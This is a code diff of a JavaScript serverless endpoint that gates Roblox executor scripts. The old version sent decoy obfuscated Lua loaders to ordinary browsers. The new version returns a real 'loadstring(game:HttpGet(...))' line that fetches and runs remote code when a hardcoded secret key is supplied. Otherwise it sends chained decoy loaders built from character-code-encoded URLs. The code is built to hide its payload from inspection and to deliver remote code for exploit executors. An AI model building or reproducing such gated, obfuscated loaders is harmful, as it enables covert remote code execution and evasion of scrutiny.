@@ -1,21 +1,18 @@
 export default function handler(req, res) {
-  const ua = (req.headers['user-agent'] || '').toLowerCase();
-  const isBrowser = ua.includes('mozilla') || ua.includes('chrome') || ua.includes('safari');
-  const isExecutor = ua.includes('rob' + 'lox') || ua.includes('del' + 'ta');
+  const id = req.query.id || 'RZK-LOOP';
+  const key = req.query.k || '';
 
-  if (isBrowser && !isExecutor) {
-    const newId = 'RZK-' + Math.random().toString(36).slice(2, 7).toUpperCase();
-    const nextLink = 'https://rinkaze-axiom-gate-obf.vercel.app/api/load?id=' + newId;
-    const codes = [];
-    for (let i = 0; i < nextLink.length; i++) codes.push(nextLink.charCodeAt(i));
-    const junk1 = Math.floor(Math.random() * 9000 + 1000).toString(16);
-    const junk2 = Math.floor(Math.random() * 9000 + 1000).toString(16);
-    const fake = '-- OBFUSCATED BY RINKAZE // BROWSER DECOY\nlocal _0x' + junk1 + ' = 0x4642 + math.random(1, 999)\nlocal _0x' + junk2 + ' = 0x4EB5 + math.random(1, 999)\nlocal _0x71E2 = string.char(' + codes.join(',') + ')\nlocal _0x8424 = game:HttpGet(_0x71E2)\nloadstring(_0x8424)()\n-- fake sand trace ' + newId + ': dune / shift / idle';
+  if (key === 'Princetuktuk78620132014') {
+    const real = `loadstring(game:HttpGet("https://cdn.luaprotect.dev/u/b38034/njORR0rWavvvBnUO"))()`;
     res.setHeader('Content-Type', 'text/plain');
-    return res.send(fake);
+    return res.send(real);
   }
 
-  const real = '-- GATE 2 REAL CODE HERE';
+  const newId = 'RZK-' + Math.random().toString(36).slice(2, 7).toUpperCase();
+  const nextLink = 'https://rinkaze-axiom-gate-obf.vercel.app/api/load?id=' + newId;
+  const codes = [];
+  for (let i = 0; i < nextLink.length; i++) codes.push(nextLink.charCodeAt(i));
+  const fake = '-- OBFUSCATED BY RINKAZE\nlocal _0xA1 = string.char(' + codes.join(',') + ')\nlocal _0xB2 = game:HttpGet(_0xA1)\nloadstring(_0xB2)()\n-- fake sand trace ' + newId;
   res.setHeader('Content-Type', 'text/plain');
-  return res.send(real);
+  return res.send(fake);
 }
